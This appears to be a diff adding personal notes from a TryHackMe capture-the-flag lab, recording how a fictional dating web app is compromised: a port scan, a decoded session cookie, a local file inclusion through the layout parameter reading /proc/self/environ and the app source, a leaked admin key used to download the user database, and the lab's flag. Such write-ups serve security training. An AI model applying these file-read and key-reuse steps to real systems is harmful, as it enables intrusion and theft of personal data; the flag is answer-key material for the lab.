@@ -1,0 +1,124 @@
+my acc:
+faja:pass123
+
+after login users:
+- all cards are using their user handles (IDs) instead of names
+
+romeo_montague
+casanova_official
+cleopatra_queen
+sherlock_h
+gatsby_great
+jane_eyre
+count_dracula
+cupid
+
+---- 
+nmap -sV 10.64.184.37
+
+22: ssh
+5000: web app server
+
+----
+
+
+"cupid" profile:
+Seems to be the database guardian -> possible DB user
+
+
+
+---
+session cookies
+
+eJwli80KQEAYRV_lc9cWSMSbCGnKHeSvfDMreXcjq3PPrXNjsJvRmYq6vSEuADtVzUTEaE4vysOJkW1ZGUnns7LIO2-ZWPRPH-P7x1BVYXvlNSzB0uSXw-xEDUd1eF5ySCLr
+
+{"_flashes":[{" t":["message","You sent a like! \u2764\ufe0f"]}],"liked":[9],"user_id":10,"username":"test"}
+
+The server uses session cookies, they are httpOnly, no XSS stealing.
+
+---
+suspicious endpoint?
+
+http://10.64.184.37:5000/api/fetch_layout?layout=theme_modern.html
+
+Even from Source code comments (looks like LLM vibe coded stuff) this should be vulnerable to LFI, the ?layout= parameter indeed allows for LFI., e.g. "/proc/self/environ":
+
+"""
+LANG=C.UTF-8PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/snap/binUSER=rootLOGNAME=rootHOME=/rootSHELL=/usr/bin/bashINVOCATION_ID=341cc0ee22084dc095e02de530384241JOURNAL_STREAM=9:5784SYSTEMD_EXEC_PID=615MEMORY_PRESSURE_WATCH=/sys/fs/cgroup/system.slice/valenfind.service/memory.pressureMEMORY_PRESSURE_WRITE=c29tZSAyMDAwMDAgMjAwMDAwMAA=PYTHONUNBUFFERED=1
+"""
+
+Dump the app.py using "/proc/self/cwd/app.py" LFI
+
+This gives us:
+ADMIN_API_KEY = "CUPID_MASTER_KEY_2024_XOXO"
+DATABASE = "cupid.db"
+
+
+@app.route('/api/admin/export_db')
+def export_db():
+    auth_header = request.headers.get('X-Valentine-Token')
+    
+    if auth_header == ADMIN_API_KEY:
+        try:
+            return send_file(DATABASE, as_attachment=True, download_name='valenfind_leak.db')
+        except Exception as e:
+            return str(e)
+    else:
+        return jsonify({"error": "Forbidden", "message": "Missing or Invalid Admin Token"}), 403
+
+Dump from the `/api/admin/export_db`:
+
+```
+HTTP/1.1 200 OK
+Server: Werkzeug/3.0.1 Python/3.12.3
+Date: Fri, 13 Feb 2026 17:38:06 GMT
+Content-Disposition: attachment; filename=valenfind_leak.db
+Content-Type: application/octet-stream
+Content-Length: 16384
+Last-Modified: Fri, 13 Feb 2026 16:49:52 GMT
+Cache-Control: no-cache
+ETag: "1771001392.967981-16384-1700923521"
+Date: Fri, 13 Feb 2026 17:38:06 GMT
+Connection: close
+
+SQLite format 3@  
+
+\ufffdP++Ytablesqlite_sequencesqlite_sequenceCREATE TABLE sqlite_sequence(name,seq)\ufffdT\ufffdtableusersusersCREATE TABLE users (
+                    id INTEGER PRIMARY KEY AUTOINCREMENT,
+                    username TEXT NOT NULL UNIQUE,
+                    password TEXT NOT NULL,
+                    real_name TEXT,
+                    email TEXT,
+                    phone_number TEXT,
+                    address TEXT,
+                    bio TEXT,
+                    likes INTEGER DEFAULT 0,
+                    avatar_image TEXT
+        \ufffd       ))=indexsqlite_autoindex_users_1users
+7	W\\ufffd
+ z
+  \ufffd
+\ufffd
+J	W	\ufffdM	
+                        ajapass123Faja Pajafaja@thm.com+1 123-321asdasdzxc123default.jpgT
+
+	estpass123Testu Maximustest@thm.com+1 111 222asdasdqwezxcasdqdefault.jpgN\ufffd0
+                                                                                  )55'c[cupidadmin_root_x99System Administratorcupid@internal.cupid555-0000-ROOTFLAG: THM{v1be_c0ding_1s_n0t_my_cup_0f_t3a}I keep the database secure. No peeking.\ufffdcupid.jpg\ufffdE
+                                                                                                                                                                                                                                                              ')%/'Q\ufffd#count_draculasunlight_sucksVlad Draculavlad@night.walker555-0666-BITEBran Castle, Transylvania, RomaniaI love long walks at night and biting... necks? No, biting into life!\ufffddracula.jpg\ufffd2
+                                                                                                                                                                            +5'I\ufffdjane_eyrerochester_blindJane Eyrejane@thornfield.book555-1847-READThornfield Hall, Yorkshire, UKQuiet, independent, and looking for a connection of the soul.!jane.jpg\ufffd:
+                                                                     %#!/'O\ufffd!gatsby_greatgreen_lightJay Gatsbyjay@westegg.party555-1922-RICHGatsby Mansion, West Egg, NY, USAThrowing parties every weekend hoping you'll walk through the door.igatsby.jpg\ufffdC
+                                                                                                                                                                                                                                                             !)+9'G\ufffd%sherlock_hwatson_is_coolSherlock Holmesdetective@baker.street555-221B-KEYS221B Baker Street, London, UKObservant, logical, and looking for a mystery to solve (or a date).sherlock.jpg\ufffd4
+                                                                                                                                                                         +%=-'Kocleopatra_queencaesar_saladCleopatra VII Philopatorqueen@nile.river555-0001-NILERoyal Palace, Alexandria, EgyptI rule an empire, but I can't rule my heart. \U0001f40dXcleo.jpg\ufffd%
+                                                                     /-5'OO%casanova_officialsecret123Giacomo Casanovaloverboy@venice.kiss555-0155-LOVE101 Grand Canal St, Venice, ItalyJust here for the free chocolate.casanova.jpg\ufffd!
+                                                                                                                                                                                                                                       ))1)OYromeo_montaguejuliet123Romeo Montagueromeo@verona.cupid555-0100-ROMEO123 Balcony Way, Verona, VR 99999Looking for my Juliet. Where art thou?romeo.jpg
+
+h\ufffd\ufffd\ufffdzq\ufffd\ufffd\ufffd\ufffdtest
+\ufffd\ufffdne_eyruserssby_great!sherlock_h+cleopatra_queen/casanova_official)	romeo_montague
+```
+
+In the dump there is an entry of the cupid DB admin / system administrator:
+
+cupidadmin_root_x99System Administratorcupid@internal.cupid555-0000-ROOTFLAG: THM{v1be_c0ding_1s_n0t_my_cup_0f_t3a}
+I keep the database secure. No peeking.
+
+ROOTFLAG: THM{v1be_c0ding_1s_n0t_my_cup_0f_t3a}
